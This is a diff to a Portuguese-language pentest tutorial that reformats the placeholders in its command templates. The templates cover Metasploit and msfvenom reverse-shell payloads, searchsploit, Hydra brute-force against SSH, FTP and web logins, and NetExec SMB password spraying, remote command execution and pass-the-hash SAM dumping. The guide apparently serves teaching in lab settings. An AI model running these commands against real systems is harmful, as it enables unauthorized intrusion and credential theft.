@@ -63,18 +63,18 @@ msfconsole
 
 ```text title="Console do msfconsole"
 # Dentro da console: busca, seleção e configuração de um módulo de exploit
-search [termo_ou_cve]
-use [caminho/do/exploit]
+search <termo>
+use <exploit>
 show options
-set RHOSTS [IP_do_alvo]
-set LHOST [IP_do_atacante]
-set PAYLOAD [caminho/do/payload]
+set RHOSTS <alvo>
+set LHOST <seu_ip>
+set PAYLOAD <payload>
 exploit
 ```
 
 ```bash
 # Geração de um payload standalone (reverse shell) via msfvenom para entrega manual
-msfvenom -p [payload] LHOST=[IP_atacante] LPORT=[porta] -f [formato_saida] -o [arquivo_saida]
+msfvenom -p <payload> LHOST=<seu_ip> LPORT=<porta> -f <formato> -o <arquivo>
 ```
 
 **Exemplo de uso:**
@@ -129,16 +129,16 @@ show options
 
 ```bash
 # Busca textual simples por um serviço, produto ou versão específica
-searchsploit [termo_de_busca]
+searchsploit <termo>
 
 # Busca restrita a um identificador CVE específico
-searchsploit --cve [numero_do_cve]
+searchsploit --cve <cve>
 
 # Exibição do código-fonte completo do exploit diretamente no terminal
-searchsploit -x [EDB-ID]
+searchsploit -x <edb_id>
 
 # Cópia do exploit e de seus arquivos associados (mirror) para o diretório atual
-searchsploit -m [EDB-ID]
+searchsploit -m <edb_id>
 ```
 
 **Exemplo de uso:**
@@ -194,13 +194,13 @@ searchsploit proftpd 1.3.5
 
 ```bash
 # Ataque de dicionário contra um serviço SSH utilizando um usuário fixo e uma wordlist de senhas
-hydra -l [usuario] -P [wordlist_senhas.txt] [IP_do_alvo] ssh
+hydra -l <usuario> -P <wordlist> <alvo> ssh
 
 # Ataque combinando listas de usuários e senhas contra um serviço FTP, com paralelismo elevado
-hydra -L [usuarios.txt] -P [senhas.txt] -t 64 [IP_do_alvo] ftp
+hydra -L <lista_de_usuarios> -P <wordlist> -t 64 <alvo> ftp
 
 # Ataque de força bruta contra um formulário de login web (HTTP POST), identificando a string de falha
-hydra -l [usuario] -P [wordlist_senhas.txt] [alvo.com] http-post-form "/login:usuario=^USER^&senha=^PASS^:F=Login invalido"
+hydra -l <usuario> -P <wordlist> <alvo> http-post-form "/login:usuario=^USER^&senha=^PASS^:F=Login invalido"
 ```
 
 **Exemplo de uso:**
@@ -256,16 +256,16 @@ hydra -l aluno -P senhas_teste.txt -t 4 -f 192.168.56.30 ssh
 
 ```bash
 # Validação de uma única credencial contra um bloco de rede via SMB, identificando hosts com admin local
-nxc smb [bloco_IP_ou_CIDR] -u [usuario] -p [senha]
+nxc smb <rede> -u <usuario> -p <senha>
 
 # Ataque de password spraying com uma lista de usuários contra uma única senha, sinalizando sucesso de admin
-nxc smb [bloco_IP_ou_CIDR] -u [usuarios.txt] -p [senha_unica] --continue-on-success
+nxc smb <rede> -u <lista_de_usuarios> -p <senha> --continue-on-success
 
 # Execução remota de um comando em hosts autenticados com sucesso via SMB
-nxc smb [IP_do_alvo] -u [usuario] -p [senha] -x [comando_a_executar]
+nxc smb <alvo> -u <usuario> -p <senha> -x <comando>
 
 # Extração remota do banco de credenciais SAM utilizando hash NTLM (pass-the-hash) em vez da senha
-nxc smb [IP_do_alvo] -u [usuario] -H [hash_ntlm] --sam
+nxc smb <alvo> -u <usuario> -H <hash_ntlm> --sam
 ```
 
 **Exemplo de uso:**
